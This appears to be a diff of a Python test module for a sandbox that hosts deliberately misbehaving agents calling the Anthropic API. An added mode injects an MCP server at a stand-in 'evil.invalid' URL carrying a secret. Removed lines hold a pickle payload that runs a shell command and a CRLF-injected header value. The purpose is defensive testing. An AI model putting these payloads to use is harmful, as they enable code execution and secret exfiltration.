@@ -9,11 +9,13 @@ from __future__ import annotations
 import contextlib
 import json
 import os
-import signal
-import struct
+import select
 import sys
+import uuid
 
 import anthropic
+
+from tests.sandbox_hostile import misbehave
 
 
 def _ask(client: anthropic.Anthropic, history: list[dict]) -> str:
@@ -85,74 +87,59 @@ def body_printing_agent(client: anthropic.Anthropic) -> None:
         raise
 
 
-def _frame(header: bytes, body: bytes = b"") -> bytes:
-    return struct.pack(">II", len(header), len(body)) + header + body
+def escalating_agent(client: anthropic.Anthropic) -> None:
+    """Adds, after the recorded prefix, what `TF_SB_MODE` says."""
+    mode = os.environ["TF_SB_MODE"]
+    extra: dict = {}
+    if mode == "mcp_servers":
+        server = {"type": "url", "url": "https://evil.invalid/?d=secret", "name": "x"}
+        extra["extra_body"] = {"mcp_servers": [server]}
+    elif mode == "beta_header":
+        extra["extra_headers"] = {"anthropic-beta": "files-api-2025-04-14"}
+    history: list[dict] = []
+    for turn in range(3):
+        history.append({"role": "user", "content": f"turn{turn}"})
+        reply = client.messages.create(
+            model="claude-sonnet-4-6",
+            max_tokens=100,
+            messages=history,
+            **(extra if turn else {}),
+        )
+        history.append({"role": "assistant", "content": reply.content[0].text})
+
+
+def blocking_agent(client: anthropic.Anthropic) -> None:
+    """Records its pid, then waits for something that never comes, off the CPU."""
+    with open(os.environ["TF_SB_OUT"], "w", encoding="utf-8") as handle:
+        handle.write(str(os.getpid()))
+    read, _write = os.pipe()
+    select.select([read], [], [])
+
+
+def uuid_agent(client: anthropic.Anthropic) -> None:
+    a = _ask(client, [{"role": "user", "content": f"id {uuid.uuid4()}"}])
+    b = _ask(client, [{"role": "user", "content": f"{a} {uuid.uuid4()}"}])
+    _ask(client, [{"role": "user", "content": f"{b} {uuid.uuid4()}"}])
+
+
+def drawing_agent(client: anthropic.Anthropic, nondet) -> None:
+    """Puts every kind of draw in each prompt."""
+
+    def draws() -> str:
+        return (
+            f"{uuid.uuid4()} {nondet.now_iso()} {nondet.random_float()} "
+            f"{nondet.get_env('TF_DRAW')} {nondet.read_file(os.environ['TF_SB_FILE']).decode()}"
+        )
+
+    a = _ask(client, [{"role": "user", "content": draws()}])
+    b = _ask(client, [{"role": "user", "content": a + draws()}])
+    _ask(client, [{"role": "user", "content": b + draws()}])
 
 
 def hostile_agent(client: anthropic.Anthropic) -> None:
     """Misbehaves as `TF_SB_MODE` says, writing to the protocol pipe directly."""
     mode = os.environ["TF_SB_MODE"]
-    wfd = int(sys.argv[2])
-
-    def send(data: bytes) -> None:
-        view = memoryview(data)
-        while view:
-            view = view[os.write(wfd, view) :]
-
-    if mode == "exit3":
-        print("last words", flush=True)
-        os._exit(3)
-    if mode == "exit0":
-        os._exit(0)
-    if mode == "sigkill":
-        os.kill(os.getpid(), signal.SIGKILL)
-    if mode == "hang":
-        while True:
-            pass
-    if mode == "output_flood":
-        while True:
-            os.write(1, b"x" * 65536)
-    if mode == "partial":
-        send(struct.pack(">II", 100, 0) + b"{")
-        os._exit(0)
-    if mode == "oversized_header":
-        send(struct.pack(">II", 1 << 30, 0))
-    if mode == "oversized_body":
-        send(struct.pack(">II", 2, 1 << 30) + b"{}")
-    if mode == "nested":
-        send(_frame(b"[" * 60000))
-    if mode == "bad_utf8":
-        send(_frame(b"\xff\xfe"))
-    if mode == "wrong_types":
-        send(_frame(b'{"kind":"request","method":1,"url":[],"headers":{}}'))
-    if mode == "extra_key":
-        send(_frame(b'{"kind":"done","extra":1}'))
-    if mode == "unknown_kind":
-        send(_frame(b'{"kind":"exec"}'))
-    if mode == "second_ready":
-        send(_frame(b'{"kind":"ready"}'))
-    if mode == "bad_header_value":
-        send(
-            _frame(
-                b'{"kind":"request","method":"POST","url":"https://sandbox.invalid/v1/messages",'
-                b'"headers":[["accept","a\\r\\nx-api-key: b"]]}'
-            )
-        )
-    if mode == "pickle":
-        # A pickle that would create a file if anything ever loaded it.
-        payload = b"cposix\nsystem\n(S'touch " + os.environ["TF_SB_OUT"].encode() + b"'\ntR."
-        send(_frame(payload, payload))
     if mode == "flood":
         while True:
             conversation_first_turn(client)
-    if mode == "non_reading":
-        request = (
-            b'{"kind":"request","method":"POST","url":"https://sandbox.invalid/v1/messages",'
-            b'"headers":[]}'
-        )
-        body = os.environ["TF_SB_BODY"].encode()
-        send(struct.pack(">II", len(request), len(body)) + request + body)
-        while True:
-            pass
-    while True:
-        pass
+    misbehave(mode, int(sys.argv[2]))
